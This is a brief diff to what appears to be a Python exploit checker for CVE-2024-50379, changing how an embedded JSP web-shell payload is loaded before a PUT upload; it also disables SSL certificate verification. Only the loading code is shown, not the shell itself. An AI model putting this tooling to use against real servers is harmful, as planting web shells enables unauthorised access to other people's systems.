@@ -13,6 +13,8 @@ import requests
 import urllib3
 from colorama import Fore, Style
 
+from common.common import get_shell_content
+
 ssl._create_default_https_context = ssl._create_unverified_context
 # 忽略HTTPS请求中的不安全请求警告
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
@@ -140,7 +142,7 @@ def check_cve_2024_50379(url, config):
         return False, None, None
 
     # 从配置字典中获取内嵌的 shell 载荷内容
-    payload = config['files'].get('shell_file_content', '<%-- 默认的 shell 内容 --%>')
+    payload = get_shell_content(config) or '<%-- 默认的 shell 内容 --%>'
 
     headers_put = {
         "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) "
